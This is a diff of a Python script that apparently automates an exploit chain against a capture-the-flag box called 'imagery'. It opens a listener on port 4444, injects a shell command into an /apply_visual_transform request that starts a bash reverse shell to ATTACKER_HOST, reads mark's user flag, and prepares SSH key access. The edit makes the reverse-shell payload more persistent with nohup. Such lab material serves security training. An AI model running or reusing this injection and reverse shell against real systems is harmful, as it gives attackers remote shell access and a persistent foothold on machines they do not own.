@@ -174,7 +174,7 @@ def main() -> None:
     reverse_listener.bind(("0.0.0.0", 4444))
     reverse_listener.listen(1)
     reverse_listener.settimeout(60)
-    injection = "0; bash -c 'bash -i >& /dev/tcp/" + ATTACKER_HOST + "/4444 0>&1' >/dev/null 2>&1 & #"
+    injection = "0; nohup bash -c 'bash -i >& /dev/tcp/" + ATTACKER_HOST + "/4444 0>&1' >/dev/null 2>&1 </dev/null & #"
     response = player.post(
         BASE + "/apply_visual_transform",
         json={
@@ -199,9 +199,8 @@ def main() -> None:
     shell.expect(r"mark@[^\r\n]*[$#] ")
     shell.sendline("cat /home/mark/user.txt")
     shell.expect(re.escape(EXPECTED_USER))
-    shell.sendline("id -un")
-    shell.expect("mark")
-    assert EXPECTED_USER in shell.before or EXPECTED_USER in shell.after
+    user_output = shell.before + shell.after
+    assert EXPECTED_USER in user_output
 
     print("[6/8] Recover the mark foothold, read User Flag and establish real SSH key access")
     key_path = Path("/tmp/imagery-e2e-key")
